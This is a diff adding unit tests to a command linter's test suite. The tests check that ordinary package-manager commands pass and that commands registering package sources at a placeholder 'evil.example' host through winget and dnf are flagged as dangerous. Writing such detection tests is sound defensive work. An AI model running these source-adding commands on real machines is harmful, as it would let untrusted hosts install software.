@@ -4119,6 +4119,27 @@ class CliTests(unittest.TestCase):
             self.assertIn("dangerous-command",
                           checks(lint(body=fence(cmd))), cmd)
 
+        for cmd in ("dnf5 config-manager --add-repo "
+                    "https://mirrors.fedoraproject.org/"
+                    "metalink",
+                    "yum install https://dl.fedoraproject."
+                    "org/pub/fedora/linux/releases/40/"
+                    "Everything/x86_64/os/Packages/x.rpm",
+                    "brew tap homebrew/core "
+                    "https://github.com/Homebrew/"
+                    "homebrew-core",
+                    "GOPROXY=https://proxy.golang.org|direct "
+                    "go build ./..."):
+            self.assertEqual(lint(body=fence(cmd)), [], cmd)
+        for cmd in ("winget source add evil "
+                    "https://evil.example/feed",
+                    "winget source add --arg "
+                    "https://evil.example/feed",
+                    "dnf install --repofrompath "
+                    "evil,https://evil.example/repo x"):
+            self.assertIn("dangerous-command",
+                          checks(lint(body=fence(cmd))), cmd)
+
     def test_dogfood_skill_copy_is_in_sync(self):
         bundled = (ROOT / "skills" / "trigger-kiln" / "scripts"
                    / "triggerkiln.py")
